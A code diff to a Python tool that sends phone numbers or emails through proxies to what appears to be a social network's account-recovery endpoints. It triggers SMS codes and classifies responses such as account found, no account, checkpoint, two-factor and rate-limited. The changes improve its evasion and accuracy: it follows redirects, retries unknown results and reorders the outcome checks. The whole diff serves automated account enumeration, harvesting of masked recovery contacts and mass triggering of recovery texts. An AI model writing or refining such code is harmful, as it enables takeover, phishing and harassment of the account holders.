@@ -27,8 +27,8 @@ _NO_ACCOUNT = re.compile(
 _CONFIRMED = re.compile(r"sent a code|we sent|enter the code")
 _MASKED = re.compile(r"(\+\d[\d\s\u2022*]{5,}\d|[\w.+-]+@[\w.-]+\.[a-z]{2,})", re.I)
 
-RETRYABLE = frozenset({"RATE_LIMITED", "PROXY_FAIL"})
-TERMINAL = frozenset({"NO_ACCOUNT", "CHECKPOINT", "2FA"})
+RETRYABLE = frozenset({"RATE_LIMITED", "PROXY_FAIL", "UNKNOWN"})
+TERMINAL = frozenset({"OK_SMS", "NO_ACCOUNT", "CHECKPOINT", "2FA"})
 
 
 @dataclass(frozen=True)
@@ -59,18 +59,20 @@ def mask(body: str) -> str | None:
 
 
 def classify(status: int, body: str, location: str | None) -> Outcome:
-    """Ordered, because every recovery page contains the word 'code'."""
+    """Success first, then the failure shapes. Checkpoint is last, not first."""
     lowered = body.removeprefix("for (;;);").lower()
+    loc = (location or "").lower()
+
     if status == 429 or "temporarily blocked" in lowered or "please try again later" in lowered:
         return Outcome("RATE_LIMITED")
-    if "checkpoint" in (location or "") or "confirm your identity" in lowered:
-        return Outcome("CHECKPOINT")
-    if "authenticator" in lowered or "two-factor" in lowered or "two factor" in lowered:
-        return Outcome("2FA")
     if _CONFIRMED.search(lowered):
         return Outcome("OK_SMS", mask(body))
     if _NO_ACCOUNT.search(lowered):
         return Outcome("NO_ACCOUNT")
+    if "authenticator" in lowered or "two-factor" in lowered or "two factor" in lowered:
+        return Outcome("2FA")
+    if "checkpoint" in loc or "confirm your identity" in lowered:
+        return Outcome("CHECKPOINT")
     return Outcome("UNKNOWN")
 
 
@@ -91,7 +93,7 @@ class Trigger:
         try:
             async with httpx.AsyncClient(
                 proxy=session.proxy_url,
-                follow_redirects=False,
+                follow_redirects=True,
                 timeout=self.timeout,
                 headers=headers,
             ) as client:
@@ -100,15 +102,20 @@ class Trigger:
                     f"{IDENTIFY}?ctx=recover&locale={geo.locale}",
                     data={"ctx": "recover", "email": number, "did_submit": "Search"},
                 )
-                ars = parse_ars(first.text)
+                landed = str(first.url).lower()
+                body = first.text
+                ars = parse_ars(body)
+
                 if ars is None:
-                    if _NO_ACCOUNT.search(first.text.lower()):
-                        return Outcome("NO_ACCOUNT")
                     if first.status_code == 429:
                         return Outcome("RATE_LIMITED")
-                    if "checkpoint" in (first.headers.get("location") or ""):
+                    if _NO_ACCOUNT.search(body.lower()):
+                        return Outcome("NO_ACCOUNT")
+                    if _CONFIRMED.search(body.lower()):
+                        return Outcome("OK_SMS", mask(body))
+                    if "checkpoint" in landed:
                         return Outcome("CHECKPOINT")
-                    return Outcome("CHECKPOINT")
+                    return Outcome("UNKNOWN")
 
                 second = await client.post(
                     f"{INITIATE}?ars={ars}&rm=sms&spc=0&fl=default_recover&wsr=0&__a=1",
@@ -119,7 +126,7 @@ class Trigger:
                     second.text,
                     second.headers.get("location"),
                 )
-        except (httpx.ProxyError, httpx.ConnectError, httpx.ConnectTimeout) as exc:
+        except (httpx.ProxyError, httpx.ConnectError, httpx.ConnectTimeout):
             return Outcome("PROXY_FAIL")
         except (httpx.ReadTimeout, httpx.RemoteProtocolError):
             return Outcome("PROXY_FAIL")
